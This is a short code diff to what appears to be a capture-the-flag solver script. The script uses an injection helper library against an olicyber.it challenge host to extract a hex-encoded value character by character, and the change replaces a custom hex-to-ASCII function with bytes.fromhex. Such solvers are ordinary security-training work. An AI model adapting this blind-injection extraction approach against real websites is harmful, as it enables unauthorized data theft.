@@ -1,15 +1,5 @@
 import injLib
 
-def hexToASCII(hexx):
-    ascii = ""
-
-    for i in range(0, len(hexx), 2):
-        part = hexx[i : i + 2]
-        ch = chr(int(part, 16))
-        ascii += ch
-    
-    return ascii
-
 inj = injLib.Inj('http://web-17.challs.olicyber.it')
 
 dictionary = '0123456789abcdef'
@@ -25,4 +15,4 @@ while True:
     else:
         break
 
-print(hexToASCII(result))
+print(bytes.fromhex(result).decode('utf-8'))
